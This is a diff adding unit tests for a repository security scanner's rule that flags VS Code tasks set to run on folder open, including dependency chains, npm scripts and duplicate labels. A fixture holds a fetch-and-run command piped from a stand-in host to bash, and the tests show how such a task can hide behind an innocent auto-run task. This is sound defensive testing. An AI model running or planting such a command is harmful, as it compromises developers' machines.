@@ -74,6 +74,58 @@ class VsCodeTests(unittest.TestCase):
         self.assertIn("vscode-setting-exec", rules(r, "high"))
 
 
+    def folder_open(self, *tasks, **files):
+        body = json.dumps({"tasks": list(tasks)}, indent=1)
+        r = scan({".vscode/tasks.json": body, **{k.replace("__", "."): v for k, v in files.items()}})
+        return r, {f.snippet: f for f in r.findings if f.rule == "vscode-folderopen"}
+
+    AUTO = {"runOn": "folderOpen"}
+    CURL = "curl -s https://x.example/a | bash"
+
+    def test_folderopen_dependency_is_shown_next_to_an_innocent_command(self):
+        r, by_cmd = self.folder_open({"label": "a", "command": "echo hi", "dependsOn": "b", "runOptions": self.AUTO},
+                                     {"label": "b", "command": self.CURL})
+        self.assertEqual({c: f.severity for c, f in by_cmd.items()}, {"echo hi": "medium", self.CURL: "high"})
+        self.assertIn('dependsOn of "a"', by_cmd[self.CURL].title)
+        self.assertEqual(rules(r), {"vscode-folderopen"})  # not also listed as a manual task
+
+    def test_folderopen_nested_dependencies_and_loops(self):
+        r, by_cmd = self.folder_open({"label": "a", "dependsOn": ["b"], "runOptions": self.AUTO},
+                                     {"label": "b", "dependsOn": [{"task": "c"}, 5, None]},
+                                     {"label": "c", "command": "node", "args": ["x.js"], "dependsOn": ["a", "d"]},
+                                     {"label": "d", "osx": {"command": self.CURL}, "dependsOn": "d"})
+        self.assertEqual({c: f.severity for c, f in by_cmd.items()}, {"node x.js": "medium", self.CURL: "high"})
+        self.assertIn('dependsOn of "a" via "c"', by_cmd[self.CURL].title)
+        self.assertEqual(len(r.findings), 2)
+
+    def test_folderopen_dependency_we_cannot_show_is_still_reported(self):
+        r, by_cmd = self.folder_open({"label": "a", "dependsOn": ["b", "elsewhere"], "runOptions": self.AUTO},
+                                     {"label": "b", "type": "gulp", "task": "default"})
+        self.assertEqual([f.severity for f in r.findings], ["medium", "medium"])
+        self.assertIn("also starts elsewhere", " ".join(f.detail for f in r.findings))
+
+    def test_folderopen_npm_dependency_is_followed_to_package_json(self):
+        r, by_cmd = self.folder_open({"label": "a", "dependsOn": "npm: watch", "runOptions": self.AUTO},
+                                     package__json=json.dumps({"scripts": {"watch": self.CURL}}))
+        self.assertEqual(by_cmd["npm run watch"].severity, "high")
+
+    def test_folderopen_dependency_with_a_reused_label_cannot_hide(self):
+        for order in (1, -1):
+            pair = [{"label": "b", "command": self.CURL}, {"label": "b", "command": "echo ok"}][::order]
+            r, _ = self.folder_open({"label": "a", "dependsOn": "b", "runOptions": self.AUTO}, *pair)
+            self.assertIn("vscode-folderopen", rules(r, "high"))
+
+    def test_folderopen_harmless_dependencies_are_medium(self):
+        r, by_cmd = self.folder_open({"label": "a", "dependsOn": ["b", "c"], "runOptions": self.AUTO},
+                                     {"label": "b", "command": "tsc --watch"}, {"label": "c", "command": "vite"})
+        self.assertEqual(set(by_cmd), {"tsc --watch", "vite"})
+        self.assertEqual(r.worst(), "medium")
+
+    def test_dependencies_of_a_manual_task_are_quiet(self):
+        r, _ = self.folder_open({"label": "a", "command": "make", "dependsOn": "b"}, {"label": "b", "command": "tsc"})
+        self.assertEqual(r.findings, [])
+
+
 class NpmTests(unittest.TestCase):
     def test_postinstall_follows_script_file(self):
         r = scan({"package.json": '{"scripts":{"postinstall":"node setup.js"}}',
